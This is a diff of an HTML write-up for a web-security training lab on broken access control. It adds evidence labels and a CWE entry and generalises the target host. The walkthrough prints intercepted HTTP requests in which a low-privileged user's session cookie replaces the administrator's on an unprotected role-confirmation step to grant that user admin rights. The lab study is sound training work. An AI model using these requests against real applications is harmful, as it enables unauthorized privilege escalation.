@@ -297,6 +297,10 @@
 <td style="text-align: left;">Broken Access Control (OWASP A01:2021)</td>
 </tr>
 <tr>
+<td style="text-align: left;"><strong>CWE</strong></td>
+<td style="text-align: left;">CWE-862 (Missing Authorization)</td>
+</tr>
+<tr>
 <td style="text-align: left;"><strong>Difficulty</strong></td>
 <td style="text-align: left;">Practitioner</td>
 </tr>
@@ -314,7 +318,7 @@
 </tr>
 </tbody>
 </table>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218132249.png" /></p>
+<p><img alt="Evidence 1 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218132249.png" /></p>
 <h3 id="attack-chain-summary">Attack Chain Summary</h3>
 <ol>
 <li><strong>Workflow Reconnaissance</strong>: Authenticated as both the administrator and a low-privileged user (<code>wiener</code>) to compare session tokens and map the administrative role-upgrade workflow under <code>/admin</code>.</li>
@@ -337,64 +341,64 @@
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
 <h3 id="31-application-reconnaissance-amp-baseline-comparison">3.1 Application Reconnaissance &amp; Baseline Comparison</h3>
 <p>Upon accessing the target environment, we explored the application and authenticated via the <strong>My Account</strong> page to establish baseline sessions for both an administrative user and a standard user (<code>wiener</code>).</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218155555.png" /></p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218155637.png" /></p>
+<p><img alt="Evidence 2 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218155555.png" /></p>
+<p><img alt="Evidence 3 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218155637.png" /></p>
 <p>Logging in as the administrator revealed the <code>/admin</code> panel.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218160038.png" /></p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218160059.png" /></p>
+<p><img alt="Evidence 4 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218160038.png" /></p>
+<p><img alt="Evidence 5 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218160059.png" /></p>
 <h3 id="32-testing-step-1-of-the-role-upgrade-workflow">3.2 Testing Step 1 of the Role-Upgrade Workflow</h3>
 <p>Inside <code>/admin</code>, we triggered a user role upgrade for <code>carlos</code> and intercepted the request with Burp Suite Proxy.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218161300.png" /></p>
+<p><img alt="Evidence 6 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218161300.png" /></p>
 <pre><code class="language-http">POST /admin-roles HTTP/1.1
-Host: &lt;lab-instance&gt;.web-security-academy.net
+Host: &lt;TARGET_HOST&gt;
 Cookie: session=&lt;ADMIN_SESSION&gt;
 Content-Type: application/x-www-form-urlencoded
-Origin: https://&lt;lab-instance&gt;.web-security-academy.net
-Referer: https://&lt;lab-instance&gt;.web-security-academy.net/admin
+Origin: https://&lt;TARGET_HOST&gt;
+Referer: https://&lt;TARGET_HOST&gt;/admin
 
 username=carlos&amp;action=upgrade
 </code></pre>
 <p>Next, we authenticated as the low-privileged user <code>wiener</code> in a separate session to obtain a standard session cookie.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218160014.png" /></p>
+<p><img alt="Evidence 7 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218160014.png" /></p>
 <p>We sent the Step 1 request to <strong>Burp Repeater</strong>, replaced the administrator cookie with <code>wiener</code>'s session cookie, and modified the target parameter to <code>username=wiener</code>.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218161630.png" /></p>
+<p><img alt="Evidence 8 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218161630.png" /></p>
 <pre><code class="language-http">POST /admin-roles HTTP/1.1
-Host: &lt;lab-instance&gt;.web-security-academy.net
+Host: &lt;TARGET_HOST&gt;
 Cookie: session=&lt;WIENER_SESSION&gt;
 Content-Type: application/x-www-form-urlencoded
-Origin: https://&lt;lab-instance&gt;.web-security-academy.net
-Referer: https://&lt;lab-instance&gt;.web-security-academy.net/admin
+Origin: https://&lt;TARGET_HOST&gt;
+Referer: https://&lt;TARGET_HOST&gt;/admin
 
 username=wiener&amp;action=upgrade
 </code></pre>
 <p>The server denied the request, confirming that Step 1 enforces proper authorization.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218161853.png" /></p>
+<p><img alt="Evidence 9 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218161853.png" /></p>
 <h3 id="33-exploiting-missing-access-control-on-step-2-confirmation">3.3 Exploiting Missing Access Control on Step 2 (Confirmation)</h3>
 <p>Proceeding as the administrator, we intercepted the second step—the confirmation prompt that finalizes the role change.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218162023.png" /></p>
+<p><img alt="Evidence 10 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218162023.png" /></p>
 <pre><code class="language-http">POST /admin-roles HTTP/2
-Host: &lt;lab-instance&gt;.web-security-academy.net
+Host: &lt;TARGET_HOST&gt;
 Cookie: session=&lt;ADMIN_SESSION&gt;
 Content-Type: application/x-www-form-urlencoded
-Origin: https://&lt;lab-instance&gt;.web-security-academy.net
-Referer: https://&lt;lab-instance&gt;.web-security-academy.net/admin-roles
+Origin: https://&lt;TARGET_HOST&gt;
+Referer: https://&lt;TARGET_HOST&gt;/admin-roles
 
 action=upgrade&amp;confirmed=true&amp;username=carlos
 </code></pre>
 <p>In Burp Repeater, we substituted <code>wiener</code>'s session cookie and changed the body parameter to <code>username=wiener</code>.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218162201.png" /></p>
+<p><img alt="Evidence 11 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218162201.png" /></p>
 <pre><code class="language-http">POST /admin-roles HTTP/2
-Host: &lt;lab-instance&gt;.web-security-academy.net
+Host: &lt;TARGET_HOST&gt;
 Cookie: session=&lt;WIENER_SESSION&gt;
 Content-Type: application/x-www-form-urlencoded
-Origin: https://&lt;lab-instance&gt;.web-security-academy.net
-Referer: https://&lt;lab-instance&gt;.web-security-academy.net/admin-roles
+Origin: https://&lt;TARGET_HOST&gt;
+Referer: https://&lt;TARGET_HOST&gt;/admin-roles
 
 action=upgrade&amp;confirmed=true&amp;username=wiener
 </code></pre>
 <h3 id="34-verification-of-privilege-escalation">3.4 Verification of Privilege Escalation</h3>
 <p>The server processed the confirmation request without verifying administrative privileges. Refreshing the browser confirmed that <code>wiener</code> now possessed full administrative access, validating the privilege escalation impact.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218162305.png" /></p>
+<p><img alt="Evidence 12 — Lab 02: Multi-Step Process with No Access Control" src="../images/Pasted%20image%2020261218162305.png" /></p>
 <hr />
 <h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
 <ul>
